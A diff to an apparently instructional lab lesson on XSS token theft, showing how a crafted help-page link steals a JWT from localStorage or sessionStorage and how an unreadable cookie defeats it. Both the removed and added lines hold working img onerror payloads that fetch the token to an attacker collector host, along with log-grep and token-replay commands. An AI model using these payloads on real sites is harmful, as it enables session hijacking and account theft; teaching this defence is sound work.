@@ -31,25 +31,20 @@ own browser, as in the last lessons.
 
 ## Demo
 
-Every link below carries the same script in the `q` part of the address. It reads the token from
-the storage named in it (this mode's own key, taken from the page's address) and sends it to the collector.
-In each part, the bot signs Erik in to the app, then opens the link.
+Every link below carries the same small script in the `q` part of the address. It takes the first value
+in the page's storage, which is the app's token, and sends it to the collector. In each part, the bot signs
+Erik in to the app, then opens the link.
 
 **1. Vulnerable.** The app keeps the token in `localStorage`. Erik opens the attacker's link:
 
 ```victim-bot
-erik-opens-help-link help#q=<img/src="x"/onerror="fetch('//{{collector}}/c?t='%2BlocalStorage.getItem('nordvik_token:'%2Blocation.pathname.slice(3,-5)))">
+erik-opens-help-link help#q=<img/src="x"/onerror="fetch(`//{{collector}}/c?t=${Object.values(localStorage)[0]}`)">
 ```
 
-The help page showed Erik a broken image and nothing else. The collector saw the request the image's
-`onerror` made, with Erik's token in it:
-
-```attacker-terminal
-grep -F '/c?t=' ~/collector.log | tail -n 1 | cut -c1-110
-```
-
-That is a JSON Web Token, signed by the portal. It is good for an hour, from anywhere. The attacker takes it
-from the log and stashes it for the page that stands in for their own browser:
+The help page showed Erik a broken image and nothing else. The collector got a request from the page with
+Erik's token in it. It is a JSON Web Token, signed by the portal, and good for an hour from anywhere. The attacker
+takes it from the log and stashes it for the page that stands in for their own browser (the helper prints how
+long it is):
 
 ```attacker-terminal
 grep -o 't=[^ ]*' ~/collector.log | tail -1 | cut -c3- | /opt/tools/use-cookie.py token-in-localstorage/vulnerable
@@ -66,18 +61,18 @@ invoices**: Erik's invoices, from the API, with no password and no sign-in.
 the tab closes" and moves the token there. Erik opens the same link:
 
 ```victim-bot
-erik-opens-help-link help#q=<img/src="x"/onerror="fetch('//{{collector}}/c?t='%2BlocalStorage.getItem('nordvik_token:'%2Blocation.pathname.slice(3,-5)))">
+erik-opens-help-link help#q=<img/src="x"/onerror="fetch(`//{{collector}}/c?t=${Object.values(localStorage)[0]}`)">
 ```
 
 ```attacker-terminal
 grep -F '/c?t=' ~/collector.log | tail -n 1 | cut -c1-110
 ```
 
-`t=null`: there is nothing in `localStorage` any more. The script runs in the tab, though, and the tab is
+`t=undefined`: there is nothing in `localStorage` any more. The script runs in the tab, though, and the tab is
 exactly where `sessionStorage` lives. The same link, with `sessionStorage`:
 
 ```victim-bot
-erik-opens-help-link help#q=<img/src="x"/onerror="fetch('//{{collector}}/c?t='%2BsessionStorage.getItem('nordvik_token:'%2Blocation.pathname.slice(3,-5)))">
+erik-opens-help-link help#q=<img/src="x"/onerror="fetch(`//{{collector}}/c?t=${Object.values(sessionStorage)[0]}`)">
 ```
 
 ```attacker-terminal
@@ -91,22 +86,14 @@ phish/use-cookie
 Press **Get invoices**: Erik's invoices again. The token was only in a different drawer.
 
 **3. Fixed.** Switch to *Fixed* (press `3`). The app no longer holds the token at all: the sign-in sets it as a
-cookie the browser sends and no script can read. Erik opens both links:
+cookie the browser sends and no script can read. Erik opens the link that read `sessionStorage` last time:
 
 ```victim-bot
-erik-opens-help-link help#q=<img/src="x"/onerror="fetch('//{{collector}}/c?t='%2BlocalStorage.getItem('nordvik_token:'%2Blocation.pathname.slice(3,-5)))">
+erik-opens-help-link help#q=<img/src="x"/onerror="fetch(`//{{collector}}/c?t=${Object.values(sessionStorage)[0]}`)">
 ```
 
-```victim-bot
-erik-opens-help-link help#q=<img/src="x"/onerror="fetch('//{{collector}}/c?t='%2BsessionStorage.getItem('nordvik_token:'%2Blocation.pathname.slice(3,-5)))">
-```
-
-Both runs succeed, which means Erik signed in on the app page and it worked for him. The script
-ran in both, and it found nothing to send:
-
-```attacker-terminal
-grep -F '/c?t=' ~/collector.log | tail -n 1 | cut -c1-110
-```
+The run succeeds, which means Erik signed in on the app page and it worked for him. The script ran too, and found
+nothing to send: the stash says `undefined` is 9 characters long.
 
 ```attacker-terminal
 grep -o 't=[^ ]*' ~/collector.log | tail -1 | cut -c3- | /opt/tools/use-cookie.py token-in-localstorage/fixed
@@ -116,8 +103,9 @@ grep -o 't=[^ ]*' ~/collector.log | tail -1 | cut -c3- | /opt/tools/use-cookie.p
 phish/use-cookie
 ```
 
-The console's field holds the word `null`, and says `Not a JSON Web Token`. **Get invoices** answers
-`401 Unauthorized`: the attacker has no token to use from their own machine.
+The console's field holds the word `undefined`, and says `Not a JSON Web Token`. **Get invoices** answers
+`401 Unauthorized`: the attacker has no token to use from their own machine. (The console sends only what is in
+its field, never a cookie, so this is what that value gets.)
 
 ## Why
 
